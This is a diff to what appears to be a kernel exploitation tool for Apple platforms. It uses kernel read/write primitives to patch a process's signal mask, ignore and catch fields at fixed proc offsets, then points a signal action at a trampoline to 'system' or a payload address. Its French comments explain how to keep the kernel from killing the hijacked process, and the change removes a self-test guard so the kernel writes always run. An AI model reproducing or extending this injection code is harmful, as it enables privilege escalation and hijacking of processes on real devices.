@@ -2796,8 +2796,19 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                 bit = 1U << 26;
                 bitw = ((uint64_t)bit) << 32;
                 sigPasse = 0;
+                // on a quand meme besoin de p_sigcatch pour que le kernel
+                // ne tue pas le processus avec l'action par defaut
+                if (ok && dp && safe(dp)) {
+                    if (sR(dp + 0x548, &w548, 8) == KRWStatusOK) s42++;
+                    if (sR(dp + 0x550, &w550, 8) == KRWStatusOK) s42++;
+                    pMask = (uint32_t)(w548 & 0xffffffffULL);
+                    pIgnore = (uint32_t)((w548 >> 32) & 0xffffffffULL);
+                    pCatch = (uint32_t)(w550 & 0xffffffffULL);
+                    pSiglist = (uint32_t)((w550 >> 32) & 0xffffffffULL);
+                }
                 [self writeRunLog:[NSString stringWithFormat:
-                    @"S42_SELFTEST_SKIP sig=%d ops=%d", sig, s42]];
+                    @"S42_SELFTEST_SKIP sig=%d catch=%#x ops=%d",
+                    sig, pCatch, s42]];
             } else {
             if (ok && dp && safe(dp)) {
                 if (sR(dp + 0x548, &w548, 8) == KRWStatusOK) s42++;
@@ -2963,17 +2974,13 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             int wProc = 0, wTramp = -1, wAct = -1, wMasq = -1;
             if (canInject) {
                 uint64_t n548 = 0, n550 = 0;
-                if (!trampSelftest) {
-                    n548 = (uint64_t)(pMask & ~bit) |
-                                    ((uint64_t)(pIgnore & ~bit) << 32);
-                    n550 = (uint64_t)(pCatch | bit) |
-                                    ((uint64_t)pSiglist << 32);
-                    if (sW(dp + 0x548, n548) == KRWStatusOK) wProc++;
-                    if (sW(dp + 0x550, n550) == KRWStatusOK) wProc++;
-                    s42 += 2;
-                } else {
-                    wProc = 2;
-                }
+                n548 = (uint64_t)(pMask & ~bit) |
+                                ((uint64_t)(pIgnore & ~bit) << 32);
+                n550 = (uint64_t)(pCatch | bit) |
+                                ((uint64_t)pSiglist << 32);
+                if (sW(dp + 0x548, n548) == KRWStatusOK) wProc++;
+                if (sW(dp + 0x550, n550) == KRWStatusOK) wProc++;
+                s42 += 2;
                 wTramp = sW(trampAddr, systemAddr);
                 wAct = sW(actAddr, trampExit ? 42ULL : payloadAddr);
                 s42 += 2;
